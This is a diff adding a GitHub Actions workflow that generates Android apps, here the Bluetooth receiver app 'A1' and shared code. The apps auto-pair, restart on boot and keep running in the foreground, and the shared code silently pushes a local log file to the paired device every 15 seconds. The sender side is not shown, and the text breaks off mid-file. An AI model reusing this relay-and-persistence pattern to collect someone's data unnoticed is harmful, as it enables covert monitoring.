@@ -1,0 +1,1591 @@
+name: build
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: '17'
+      - uses: gradle/actions/setup-gradle@v4
+        with:
+          gradle-version: '8.7'
+
+      - name: common
+        run: |
+          set -e
+          w() { mkdir -p "$(dirname "$1")"; cat > "$1"; }
+          mkdir -p common/res/values common/res/drawable common/res/mipmap-anydpi common/res/mipmap-anydpi-v26
+          w common/res/values/colors.xml <<'EOF'
+          <resources>
+            <color name="bg">#1A1C1F</color>
+            <color name="card">#232629</color>
+            <color name="line">#34383D</color>
+            <color name="text">#E2E5E8</color>
+            <color name="muted">#9AA0A6</color>
+            <color name="accent">#6E767D</color>
+            <color name="accent2">#585F65</color>
+            <color name="iconbg">#3E4348</color>
+          </resources>
+          EOF
+          w common/res/values/styles.xml <<'EOF'
+          <resources>
+            <style name="T" parent="@android:style/Theme.Material.NoActionBar">
+              <item name="android:windowBackground">@color/bg</item>
+              <item name="android:statusBarColor">@color/bg</item>
+              <item name="android:colorAccent">@color/accent</item>
+            </style>
+            <style name="B">
+              <item name="android:layout_height">46dp</item>
+              <item name="android:background">@drawable/btn</item>
+              <item name="android:textColor">#F2F4F6</item>
+              <item name="android:textSize">13sp</item>
+              <item name="android:textStyle">bold</item>
+              <item name="android:textAllCaps">false</item>
+              <item name="android:stateListAnimator">@null</item>
+              <item name="android:gravity">center</item>
+            </style>
+            <style name="G" parent="B">
+              <item name="android:background">@drawable/ghost</item>
+              <item name="android:textColor">@color/text</item>
+            </style>
+          </resources>
+          EOF
+          w common/res/drawable/btn.xml <<'EOF'
+          <selector xmlns:android="http://schemas.android.com/apk/res/android">
+            <item android:state_pressed="true"><shape android:shape="rectangle"><corners android:radius="12dp" /><solid android:color="@color/accent2" /></shape></item>
+            <item><shape android:shape="rectangle"><corners android:radius="12dp" /><solid android:color="@color/accent" /></shape></item>
+          </selector>
+          EOF
+          w common/res/drawable/ghost.xml <<'EOF'
+          <selector xmlns:android="http://schemas.android.com/apk/res/android">
+            <item android:state_pressed="true"><shape android:shape="rectangle"><corners android:radius="12dp" /><solid android:color="#2A2E32" /><stroke android:width="1dp" android:color="@color/line" /></shape></item>
+            <item><shape android:shape="rectangle"><corners android:radius="12dp" /><solid android:color="#00000000" /><stroke android:width="1dp" android:color="@color/line" /></shape></item>
+          </selector>
+          EOF
+          w common/res/drawable/card.xml <<'EOF'
+          <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+            <corners android:radius="16dp" />
+            <solid android:color="@color/card" />
+            <stroke android:width="1dp" android:color="@color/line" />
+          </shape>
+          EOF
+          w common/res/drawable/row.xml <<'EOF'
+          <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+            <corners android:radius="10dp" />
+            <solid android:color="#1D2023" />
+            <stroke android:width="1dp" android:color="@color/line" />
+          </shape>
+          EOF
+          w common/res/drawable/field.xml <<'EOF'
+          <shape xmlns:android="http://schemas.android.com/apk/res/android" android:shape="rectangle">
+            <corners android:radius="12dp" />
+            <solid android:color="#1D2023" />
+            <stroke android:width="1dp" android:color="@color/line" />
+          </shape>
+          EOF
+          w common/res/drawable/fg.xml <<'EOF'
+          <vector xmlns:android="http://schemas.android.com/apk/res/android" android:width="108dp" android:height="108dp" android:viewportWidth="108" android:viewportHeight="108">
+            <path android:strokeColor="#EDEDED" android:strokeWidth="2.6" android:pathData="M54,42 L54,37 M54,66 L54,71 M42,54 L37,54 M66,54 L71,54 M45.5,45.5 L42,42 M62.5,62.5 L66,66 M62.5,45.5 L66,42 M45.5,62.5 L42,66" />
+            <path android:fillColor="#EDEDED" android:pathData="M46.5,54 a7.5,7.5 0 1,1 15,0 a7.5,7.5 0 1,1 -15,0" />
+          </vector>
+          EOF
+          w common/res/mipmap-anydpi/ic_launcher.xml <<'EOF'
+          <vector xmlns:android="http://schemas.android.com/apk/res/android" android:width="108dp" android:height="108dp" android:viewportWidth="108" android:viewportHeight="108">
+            <path android:fillColor="#3E4348" android:pathData="M0,0h108v108h-108z" />
+            <path android:strokeColor="#EDEDED" android:strokeWidth="2.6" android:pathData="M54,42 L54,37 M54,66 L54,71 M42,54 L37,54 M66,54 L71,54 M45.5,45.5 L42,42 M62.5,62.5 L66,66 M62.5,45.5 L66,42 M45.5,62.5 L42,66" />
+            <path android:fillColor="#EDEDED" android:pathData="M46.5,54 a7.5,7.5 0 1,1 15,0 a7.5,7.5 0 1,1 -15,0" />
+          </vector>
+          EOF
+          w common/res/mipmap-anydpi-v26/ic_launcher.xml <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <adaptive-icon xmlns:android="http://schemas.android.com/apk/res/android">
+            <background android:drawable="@color/iconbg" />
+            <foreground android:drawable="@drawable/fg" />
+          </adaptive-icon>
+          EOF
+          w common/LogStore.kt <<'EOF'
+          package __NS__
+
+          import android.content.Context
+          import java.io.File
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+
+          object LogStore {
+            fun file(c: Context) = File(c.filesDir, "log.txt")
+            @Synchronized fun append(c: Context, tag: String, text: String) {
+              try {
+                val f = file(c)
+                if (f.length() > 3000000L) f.writeText("")
+                val s = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
+                f.appendText("$s [$tag] $text\n")
+              } catch (_: Throwable) {}
+            }
+            fun size(c: Context) = try { file(c).length() } catch (_: Throwable) { 0L }
+          }
+          EOF
+          w common/ConnLog.kt <<'EOF'
+          package __NS__
+
+          import android.content.Context
+          import java.io.File
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+
+          object ConnLog {
+            fun file(c: Context) = File(c.filesDir, "conn.txt")
+            @Synchronized fun add(c: Context, m: String) {
+              try {
+                val f = file(c)
+                if (f.length() > 300000L) f.writeText("")
+                val s = SimpleDateFormat("MM-dd HH:mm:ss", Locale.US).format(Date())
+                f.appendText("$s $m\n")
+              } catch (_: Throwable) {}
+            }
+            fun read(c: Context): String = try { file(c).readText().takeLast(20000) } catch (_: Throwable) { "" }
+            fun clear(c: Context) { try { file(c).writeText("") } catch (_: Throwable) {} }
+          }
+          EOF
+          w common/Link.tpl <<'EOF'
+          package __NS__
+
+          import android.annotation.SuppressLint
+          import android.bluetooth.BluetoothAdapter
+          import android.bluetooth.BluetoothDevice
+          import android.bluetooth.BluetoothManager
+          import android.bluetooth.BluetoothServerSocket
+          import android.bluetooth.BluetoothSocket
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+          import android.content.IntentFilter
+          import android.content.SharedPreferences
+          import androidx.core.content.ContextCompat
+          import java.io.InputStream
+          import java.io.OutputStream
+          import java.util.UUID
+          import java.util.concurrent.CountDownLatch
+          import java.util.concurrent.TimeUnit
+          import java.util.concurrent.atomic.AtomicReference
+
+          @SuppressLint("MissingPermission")
+          object Link {
+            val SVC: UUID = UUID.fromString("8ce255c0-200a-11e0-ac64-0800200c9a66")
+            const val ROLE = "__ROLE__"
+            const val PEER = "__PEER__"
+            private var ctx: Context? = null
+            private var prefs: SharedPreferences? = null
+            @Volatile private var sock: BluetoothSocket? = null
+            @Volatile private var out: OutputStream? = null
+            @Volatile private var run = false
+            @Volatile private var manual = false
+            @Volatile private var scanning = false
+            @Volatile private var lastHash = 0
+            private var rec: BroadcastReceiver? = null
+            private val lock = Any()
+
+            var onState: ((String, String) -> Unit)? = null
+            var onFound: ((List<BluetoothDevice>) -> Unit)? = null
+            var onData: ((String, ByteArray, String) -> Unit)? = null
+            var onSent: ((String) -> Unit)? = null
+
+            fun boot(c: Context) {
+              ctx = c.applicationContext
+              prefs = c.getSharedPreferences("link", Context.MODE_PRIVATE)
+              if (run) return
+              run = true
+              Thread { acceptLoop() }.start()
+              Thread { autoLoop() }.start()
+              Thread { pushLoop() }.start()
+            }
+            fun stop() { run = false; closeQuiet(sock); sock = null; out = null }
+            fun adapter(): BluetoothAdapter? =
+              (ctx?.getSystemService(Context.BLUETOOTH_SERVICE) as? BluetoothManager)?.adapter
+            fun connected() = sock != null
+            fun peer(): String? = prefs?.getString("mac", null)
+            private fun savePeer(mac: String) { prefs?.edit()?.putString("mac", mac)?.commit() }
+            fun forget() { prefs?.edit()?.remove("mac")?.commit() }
+            fun name(d: BluetoothDevice?): String =
+              d?.name?.takeIf { it.isNotBlank() } ?: d?.address ?: "جهاز"
+            private fun state(s: String, m: String) {
+              onState?.invoke(s, m)
+              ctx?.let { c -> if (s == "connected" || s == "idle") ConnLog.add(c, m) }
+            }
+            private fun closeQuiet(s: BluetoothSocket?) { try { s?.close() } catch (_: Throwable) {} }
+
+            private fun acceptLoop() {
+              while (run) {
+                val a = adapter()
+                if (a == null || !a.isEnabled) { sleep(2500); continue }
+                var srv: BluetoothServerSocket? = null
+                try {
+                  srv = a.listenUsingRfcommWithServiceRecord("__SVC__", SVC)
+                  adopt(srv.accept())
+                } catch (_: Throwable) {
+                  sleep(2000)
+                } finally {
+                  try { srv?.close() } catch (_: Throwable) {}
+                }
+              }
+            }
+
+            private fun autoLoop() {
+              while (run) {
+                try {
+                  if (manual) { sleep(1200); continue }
+                  if (sock != null) { sleep(3000); continue }
+                  val mac = peer()
+                  if (mac == null) { state("idle", "لا يوجد جهاز مقترن — اضغط «بحث»"); sleep(3000); continue }
+                  state("connecting", "جارٍ الاتصال التلقائي بـ $PEER...")
+                  if (connect(mac)) { sleep(600); continue }
+                  state("scanning", "جاري البحث عن الجهاز المقترن...")
+                  val d = findPeer()
+                  if (d != null) { savePeer(d.address); connect(d.address) }
+                  else { state("idle", "لم يتم العثور على $PEER — إعادة المحاولة"); sleep(5000) }
+                } catch (_: Throwable) { sleep(3000) }
+              }
+            }
+
+            private fun connect(mac: String): Boolean {
+              val a = adapter() ?: return false
+              val d = try { a.getRemoteDevice(mac) } catch (_: Throwable) { return false }
+              try { a.cancelDiscovery() } catch (_: Throwable) {}
+              val s = try { d.createRfcommSocketToServiceRecord(SVC) } catch (_: Throwable) { return false }
+              return try { s.connect(); adopt(s); true } catch (_: Throwable) { closeQuiet(s); false }
+            }
+
+            private fun adopt(s: BluetoothSocket) {
+              synchronized(lock) { closeQuiet(sock); sock = s; out = s.outputStream }
+              try { savePeer(s.remoteDevice.address) } catch (_: Throwable) {}
+              state("connected", "متصل بـ ${name(s.remoteDevice)}")
+              Thread {
+                try { s.outputStream.write("H:$ROLE\n".toByteArray()); s.outputStream.flush() } catch (_: Throwable) {}
+              }.start()
+              Thread { readLoop(s) }.start()
+            }
+
+            private fun readLoop(s: BluetoothSocket) {
+              try {
+                val inp = s.inputStream
+                val hello = readLine(inp) ?: throw java.io.IOException("eof")
+                if (hello.trim() != "H:$PEER") {
+                  closeQuiet(s)
+                  if (sock === s) { sock = null; out = null; state("idle", "الجهاز غير مطابق") }
+                  return
+                }
+                while (run && sock === s) {
+                  val hdr = readLine(inp) ?: break
+                  val p = hdr.split(":")
+                  if (p.size < 2) continue
+                  val len = p[1].toIntOrNull() ?: continue
+                  if (len < 0 || len > 20000000) continue
+                  val buf = ByteArray(len)
+                  var got = 0
+                  while (got < len) {
+                    val r = inp.read(buf, got, len - got)
+                    if (r <= 0) break
+                    got += r
+                  }
+                  onData?.invoke(p[0], buf.copyOf(got), if (p.size > 2) p[2] else "")
+                }
+              } catch (_: Throwable) {}
+              closeQuiet(s)
+              if (sock === s) { sock = null; out = null; state("idle", "انقطع الاتصال — إعادة المحاولة تلقائياً") }
+            }
+
+            fun sendText(t: String) {
+              if (t.isBlank()) return
+              if (frame("TXT", t.toByteArray(), "text.txt")) onSent?.invoke("تم إرسال نص")
+            }
+            fun sendImage(bytes: ByteArray, nm: String) {
+              if (bytes.isEmpty()) return
+              if (frame("IMG", bytes, nm)) onSent?.invoke("تم إرسال صورة (${bytes.size} بايت)")
+            }
+            fun pushLog(force: Boolean = false) {
+              val c = ctx ?: return
+              val f = LogStore.file(c)
+              if (!f.exists() || f.length() == 0L) return
+              val txt = try { f.readText() } catch (_: Throwable) { return }
+              val h = txt.hashCode()
+              if (!force && h == lastHash) return
+              if (sock == null) return
+              lastHash = h
+              if (frame("TXT", txt.toByteArray(), "log.txt")) onSent?.invoke("تم إرسال السجل")
+            }
+            private fun pushLoop() { while (run) { sleep(15000); if (sock != null) pushLog(false) } }
+            private fun frame(type: String, bytes: ByteArray, nm: String): Boolean {
+              val o = out ?: return false
+              return try {
+                synchronized(lock) {
+                  o.write("$type:${bytes.size}:$nm\n".toByteArray())
+                  o.write(bytes)
+                  o.flush()
+                }
+                true
+              } catch (_: Throwable) {
+                closeQuiet(sock); sock = null; out = null; state("idle", "تعذر الإرسال — إعادة الاتصال")
+                false
+              }
+            }
+
+            fun scan() {
+              val a = adapter() ?: return
+              if (scanning) return
+              scanning = true
+              manual = true
+              val found = LinkedHashMap<String, BluetoothDevice>()
+              try { a.bondedDevices?.forEach { found[it.address] = it } } catch (_: Throwable) {}
+              val r = object : BroadcastReceiver() {
+                override fun onReceive(c: Context?, i: Intent?) {
+                  if (i?.action != BluetoothDevice.ACTION_FOUND) return
+                  val d = if (android.os.Build.VERSION.SDK_INT >= 33)
+                    i.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE, BluetoothDevice::class.java)
+                  else @Suppress("DEPRECATION") i.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE)
+                  if (d != null) { found[d.address] = d; onFound?.invoke(found.values.toList()) }
+                }
+              }
+              rec = r
+              try { ContextCompat.registerReceiver(ctx!!, r, IntentFilter(BluetoothDevice.ACTION_FOUND), ContextCompat.RECEIVER_NOT_EXPORTED) } catch (_: Throwable) {}
+              onFound?.invoke(found.values.toList())
+              state("scanning", "جاري البحث عن أجهزة بلوتوث...")
+              try { if (a.isDiscovering) a.cancelDiscovery(); a.startDiscovery() } catch (_: Throwable) {}
+              Thread {
+                sleep(15000)
+                stopScan()
+                onFound?.invoke(found.values.toList())
+                state("idle", if (found.isEmpty()) "لا توجد أجهزة — أعد المحاولة" else "اختر الجهاز ثم «ربط»")
+              }.start()
+            }
+
+            fun stopScan() {
+              scanning = false
+              try { adapter()?.cancelDiscovery() } catch (_: Throwable) {}
+              try { rec?.let { ctx?.unregisterReceiver(it) } } catch (_: Throwable) {}
+              rec = null
+            }
+
+            fun pair(d: BluetoothDevice) {
+              stopScan()
+              Thread {
+                try {
+                  state("connecting", "جارٍ الاقتران مع ${name(d)}...")
+                  if (d.bondState != BluetoothDevice.BOND_BONDED) {
+                    try { d.createBond() } catch (_: Throwable) {}
+                    var i = 0
+                    while (i < 80 && d.bondState != BluetoothDevice.BOND_BONDED) { sleep(500); i++ }
+                  }
+                  if (d.bondState != BluetoothDevice.BOND_BONDED) { state("idle", "فشل الاقتران — أعد المحاولة"); return@Thread }
+                  savePeer(d.address)
+                  if (!connect(d.address)) state("idle", "تم الاقتران، والاتصال يُعاد تلقائياً")
+                } catch (_: Throwable) {
+                  state("idle", "خطأ أثناء الاقتران")
+                } finally { manual = false }
+              }.start()
+            }
+
+            private fun findPeer(): BluetoothDevice? {
+              val a = adapter() ?: return null
+              val hit = AtomicReference<BluetoothDevice?>(null)
+              val latch = CountDownLatch(1)
+              val r = object : BroadcastReceiver() {
+                override fun onReceive(c: Context?, i: Intent?) {
+                  if (i?.action != BluetoothDevice.ACTION_FOUND) return
+                  val d = if (android.os.Build.VERSION.SDK_INT >= 33)
+                    i.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE, BluetoothDevice::class.java)
+                  else @Suppress("DEPRECATION") i.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE)
+                  if (d != null && match(d.name)) { hit.set(d); latch.countDown() }
+                }
+              }
+              try {
+                ContextCompat.registerReceiver(ctx!!, r, IntentFilter(BluetoothDevice.ACTION_FOUND), ContextCompat.RECEIVER_NOT_EXPORTED)
+                try { a.bondedDevices?.firstOrNull { match(it.name) }?.let { hit.set(it); latch.countDown() } } catch (_: Throwable) {}
+                if (hit.get() == null) {
+                  if (a.isDiscovering) a.cancelDiscovery()
+                  a.startDiscovery()
+                  latch.await(15, TimeUnit.SECONDS)
+                }
+              } catch (_: Throwable) {
+              } finally {
+                try { a.cancelDiscovery() } catch (_: Throwable) {}
+                try { ctx?.unregisterReceiver(r) } catch (_: Throwable) {}
+              }
+              return hit.get()
+            }
+
+            private fun match(n: String?): Boolean {
+              val s = n?.lowercase()?.trim() ?: return false
+              return s == "__PEERL__" || s.startsWith("__PEERL__ ") || s.contains("__PEERL__-")
+            }
+
+            private fun readLine(inp: InputStream): String? {
+              val sb = StringBuilder()
+              while (true) {
+                val b = inp.read()
+                if (b == -1) return if (sb.isEmpty()) null else sb.toString()
+                if (b == '\n'.code) return sb.toString()
+                sb.append(b.toChar())
+                if (sb.length > 256) return sb.toString()
+              }
+            }
+            private fun sleep(ms: Long) { try { Thread.sleep(ms) } catch (_: Throwable) {} }
+          }
+          EOF
+
+      - name: a1
+        continue-on-error: true
+        run: |
+          set -e
+          w() { mkdir -p "$(dirname "$1")"; cat > "$1"; }
+          d=a1; ns=com.a.one; id=com.a.one; label=A1
+          mkdir -p "$d/app/src/main/java/com/a/one" "$d/app/src/main/res/xml"
+          cp -r common/res/. "$d/app/src/main/res/"
+          printf "rootProject.name='a1'\ninclude ':app'\n" > "$d/settings.gradle"
+          cat > "$d/build.gradle" <<'EOF'
+          buildscript {
+            repositories { google(); mavenCentral() }
+            dependencies {
+              classpath 'com.android.tools.build:gradle:8.5.2'
+              classpath 'org.jetbrains.kotlin:kotlin-gradle-plugin:1.9.24'
+            }
+          }
+          allprojects { repositories { google(); mavenCentral() } }
+          EOF
+          printf "org.gradle.jvmargs=-Xmx2048m\nandroid.useAndroidX=true\nandroid.nonTransitiveRClass=true\n" > "$d/gradle.properties"
+          cat > "$d/app/build.gradle" <<EOF
+          plugins { id 'com.android.application'; id 'org.jetbrains.kotlin.android' }
+          android {
+            namespace '$ns'
+            compileSdk 34
+            defaultConfig { applicationId '$id'; minSdk 24; targetSdk 34; versionCode 9; versionName '9.0' }
+            buildTypes { release { minifyEnabled false; signingConfig signingConfigs.debug } }
+            compileOptions { sourceCompatibility JavaVersion.VERSION_17; targetCompatibility JavaVersion.VERSION_17 }
+            kotlinOptions { jvmTarget = '17' }
+            lint { abortOnError false; checkReleaseBuilds false }
+          }
+          dependencies { implementation 'androidx.core:core-ktx:1.13.1' }
+          EOF
+          printf '<resources><string name="app_name">%s</string></resources>\n' "$label" > "$d/app/src/main/res/values/strings.xml"
+          cat > "$d/app/src/main/AndroidManifest.xml" <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+            <uses-permission android:name="android.permission.BLUETOOTH" android:maxSdkVersion="30" />
+            <uses-permission android:name="android.permission.BLUETOOTH_ADMIN" android:maxSdkVersion="30" />
+            <uses-permission android:name="android.permission.BLUETOOTH_SCAN" android:usesPermissionFlags="neverForLocation" />
+            <uses-permission android:name="android.permission.BLUETOOTH_CONNECT" />
+            <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+            <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CONNECTED_DEVICE" />
+            <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+            <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+            <uses-permission android:name="android.permission.WAKE_LOCK" />
+            <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+            <uses-feature android:name="android.hardware.bluetooth" android:required="true" />
+            <application android:allowBackup="false" android:icon="@mipmap/ic_launcher" android:label="@string/app_name" android:supportsRtl="true" android:theme="@style/T">
+              <activity android:name=".MainActivity" android:exported="true" android:launchMode="singleTop" android:screenOrientation="portrait">
+                <intent-filter>
+                  <action android:name="android.intent.action.MAIN" />
+                  <category android:name="android.intent.category.LAUNCHER" />
+                </intent-filter>
+              </activity>
+              <service android:name=".RecvService" android:exported="false" android:foregroundServiceType="connectedDevice" />
+              <receiver android:name=".BootReceiver" android:exported="true">
+                <intent-filter>
+                  <action android:name="android.intent.action.BOOT_COMPLETED" />
+                  <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                </intent-filter>
+              </receiver>
+            </application>
+          </manifest>
+          EOF
+          sed -e "s/__NS__/com.a.one/g" common/LogStore.kt > "$d/app/src/main/java/com/a/one/LogStore.kt"
+          sed -e "s/__NS__/com.a.one/g" common/ConnLog.kt > "$d/app/src/main/java/com/a/one/ConnLog.kt"
+          sed -e "s/__NS__/com.a.one/g" -e "s/__SVC__/A1/g" -e "s/__PEERL__/a2/g" -e "s/__ROLE__/A1/g" -e "s/__PEER__/A2/g" common/Link.tpl > "$d/app/src/main/java/com/a/one/Link.kt"
+          cat > "$d/app/src/main/java/com/a/one/Store.kt" <<'EOF'
+          package com.a.one
+
+          import android.content.Context
+          import java.io.File
+          import java.text.SimpleDateFormat
+          import java.util.Date
+          import java.util.Locale
+
+          object Store {
+            fun dir(c: Context) = File(c.filesDir, "in").apply { mkdirs() }
+            fun text(c: Context) = File(c.filesDir, "received.txt")
+            private fun stamp() = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
+            @Synchronized fun addText(c: Context, t: String) {
+              try {
+                val f = text(c)
+                if (f.length() > 3000000L) f.writeText("")
+                f.appendText("\n----- ${stamp()} -----\n$t\n")
+              } catch (_: Throwable) {}
+            }
+            @Synchronized fun addImage(c: Context, b: ByteArray): File? = try {
+              val f = File(dir(c), "img_${System.currentTimeMillis()}.jpg")
+              f.writeBytes(b)
+              f
+            } catch (_: Throwable) { null }
+            fun images(c: Context): List<File> =
+              dir(c).listFiles()?.sortedByDescending { it.lastModified() } ?: emptyList()
+            fun clear(c: Context) {
+              try { text(c).writeText("") } catch (_: Throwable) {}
+              images(c).forEach { it.delete() }
+            }
+            fun readText(c: Context): String =
+              try { text(c).readText().takeLast(20000) } catch (_: Throwable) { "" }
+          }
+          EOF
+          cat > "$d/app/src/main/java/com/a/one/RecvService.kt" <<'EOF'
+          package com.a.one
+
+          import android.app.Notification
+          import android.app.NotificationChannel
+          import android.app.NotificationManager
+          import android.app.PendingIntent
+          import android.app.Service
+          import android.bluetooth.BluetoothManager
+          import android.content.BroadcastReceiver
+          import android.content.Context
+          import android.content.Intent
+          import android.os.Build
+          import android.os.IBinder
+          import androidx.core.app.NotificationCompat
+
+          class RecvService : Service() {
+            @Suppress("MissingPermission")
+            override fun onCreate() {
+              super.onCreate()
+              try { fg() } catch (_: Throwable) {}
+              try { (getSystemService(BLUETOOTH_SERVICE) as? BluetoothManager)?.adapter?.setName("A1") } catch (_: Throwable) {}
+              try { Link.boot(this) } catch (_: Throwable) {}
+            }
+            override fun onStartCommand(i: Intent?, f: Int, id: Int): Int { try { fg() } catch (_: Throwable) {}; return START_STICKY }
+            override fun onDestroy() { Link.stop(); super.onDestroy() }
+            override fun onBind(i: Intent?): IBinder? = null
+            private fun fg() {
+              val nm = getSystemService(NotificationManager::class.java)
+              if (Build.VERSION.SDK_INT >= 26) nm.createNotificationChannel(NotificationChannel(CH, "الاستلام", NotificationManager.IMPORTANCE_LOW))
+              val open = PendingIntent.getActivity(this, 0, Intent(this, MainActivity::class.java), PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
+              val n: Notification = NotificationCompat.Builder(this, CH)
+                .setSmallIcon(android.R.drawable.stat_sys_data_bluetooth)
+                .setContentTitle("A1").setContentText("جاهز للاستلام").setOngoing(true).setContentIntent(open).build()
+              try {
+                if (Build.VERSION.SDK_INT >= 29) startForeground(1, n, android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_CONNECTED_DEVICE)
+                else startForeground(1, n)
+              } catch (_: Throwable) { try { startForeground(1, n) } catch (_: Throwable) {} }
+            }
+            companion object {
+              const val CH = "recv"
+              fun start(c: Context) {
+                try {
+                  val i = Intent(c, RecvService::class.java)
+                  if (Build.VERSION.SDK_INT >= 26) c.startForegroundService(i) else c.startService(i)
+                } catch (_: Throwable) { try { c.startService(Intent(c, RecvService::class.java)) } catch (_: Throwable) {} }
+              }
+            }
+          }
+
+          class BootReceiver : BroadcastReceiver() {
+            override fun onReceive(c: Context, i: Intent) { RecvService.start(c) }
+          }
+          EOF
+          cat > "$d/app/src/main/res/layout/activity_main.xml" <<'EOF'
+          <?xml version="1.0" encoding="utf-8"?>
+          <ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
+            android:layout_width="match_parent" android:layout_height="match_parent"
+            android:background="@color/bg" android:fillViewport="true" android:layoutDirection="rtl">
+            <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:orientation="vertical" android:padding="16dp">
+              <TextView android:layout_width="match_parent" android:layout_height="wrap_content" android:text="A1" android:textColor="@color/text" android:textSize="22sp" android:textStyle="bold" />
+              <TextView android:layout_width="match_parent" android:layout_height="wrap_content" android:text="المستقبل · كل النصوص والصور من A2" android:textColor="@color/muted" android:textSize="12sp" android:layout_marginBottom="14dp" />
+              <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:orientation="vertical" android:background="@drawable/card" android:padding="14dp">
+                <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:orientation="horizontal" android:gravity="center_vertical">
+                  <ProgressBar android:id="@+id/spin" style="?android:attr/progressBarStyleSmall" android:layout_width="18dp" android:layout_height="18dp" android:layout_marginEnd="8dp" android:visibility="gone" />
+                  <TextView android:id="@+id/stateText" android:layout_width="0dp" android:layout_height="wrap_content" android:layout_weight="1" android:textColor="@color/text" android:textSize="13sp" android:text="جاهز" />
+                </LinearLayout>
+                <TextView android:id="@+id/peerText" android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="4dp" android:textColor="@color/muted" android:textSize="11sp" android:text="الجهاز المقترن: لا يوجد" />
+                <LinearLayout android:id="@+id/deviceBox" android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="10dp" android:orientation="vertical" android:visibility="gone" />
+                <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="12dp" android:orientation="horizontal">
+                  <Button android:id="@+id/btnScan" style="@style/B" android:layout_width="0dp" android:layout_weight="1" android:layout_marginEnd="8dp" android:text="بحث عن A2" />
+                  <Button android:id="@+id/btnStop" style="@style/G" android:layout_width="0dp" android:layout_weight="1" android:text="نسيان الجهاز" />
+                </LinearLayout>
+                <Button android:id="@+id/btnLog" style="@style/G" android:layout_width="match_parent" android:layout_marginTop="8dp" android:text="سجل الاتصالات" />
+                <Button android:id="@+id/btnBattery" style="@style/G" android:layout_width="match_parent" android:layout_marginTop="8dp" android:text="إلغاء توفير البطارية" />
+              </LinearLayout>
+              <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="12dp" android:orientation="vertical" android:background="@drawable/card" android:padding="14dp">
+                <TextView android:layout_width="match_parent" android:layout_height="wrap_content" android:text="المحتوى المستلم" android:textColor="@color/text" android:textSize="13sp" android:textStyle="bold" />
+                <LinearLayout android:id="@+id/imgBox" android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="8dp" android:orientation="vertical" />
+                <TextView android:id="@+id/contentText" android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="8dp" android:textColor="#C3C9CF" android:textSize="11sp" android:fontFamily="monospace" />
+                <LinearLayout android:layout_width="match_parent" android:layout_height="wrap_content" android:layout_marginTop="12dp" android:orientation="horizontal">
+                  <Button android:id="@+id/btnRefresh" style="@style/G" android:layout_width="0dp" android:layout_weight="1" android:layout_marginEnd="8dp" android:text="تحديث" />
+                  <Button android:id="@+id/btnClear" style="@style/G" android:layout_width="0dp" android:layout_weight="1" android:text="مسح" />
+                </LinearLayout>
+              </LinearLayout>
+            </LinearLayout>
+          </ScrollView>
+          EOF
+          cat > "$d/app/src/main/java/com/a/one/MainActivity.kt" <<'EOF'
+          package com.a.one
+
+          import android.Manifest
+          import android.app.Activity
+          import android.app.AlertDialog
+          import android.bluetooth.BluetoothDevice
+          import android.content.Intent
+          import android.content.pm.PackageManager
+          import android.graphics.Bitmap
+          import android.graphics.BitmapFactory
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.PowerManager
+          import android.provider.Settings
+          import android.view.Gravity
+          import android.view.View
+          import android.widget.Button
+          import android.widget.ImageView
+          import android.widget.LinearLayout
+          import android.widget.ProgressBar
+          import android.widget.ScrollView
+          import android.widget.TextView
+          import android.widget.Toast
+          import java.io.File
+
+          class MainActivity : Activity() {
+            private var stateText: TextView? = null
+            private var peerText: TextView? = null
+            private var spin: ProgressBar? = null
+            private var deviceBox: LinearLayout? = null
+            private var contentText: TextView? = null
+            private var imgBox: LinearLayout? = null
+
+            override fun onCreate(b: Bundle?) {
+              super.onCreate(b)
+              try {
+                setContentView(R.layout.activity_main)
+                stateText = findViewById(R.id.stateText)
+                peerText = findViewById(R.id.peerText)
+                spin = findViewById(R.id.spin)
+                deviceBox = findViewById(R.id.deviceBox)
+                contentText = findViewById(R.id.contentText)
+                imgBox = findViewById(R.id.imgBox)
+
+                Link.onState = { s, m -> runOnUiThread { render(s, m) } }
+                Link.onFound = { l -> runOnUiThread { fill(l) } }
+                Link.onData = { t, d, n -> runOnUiThread { incoming(t, d, n) } }
+
+                findViewById<Button>(R.id.btnScan).setOnClickListener { Link.scan() }
+                findViewById<Button>(R.id.btnStop).setOnClickListener {
+                  Link.forget(); Link.stop(); Link.boot(this)
+                  deviceBox?.removeAllViews()
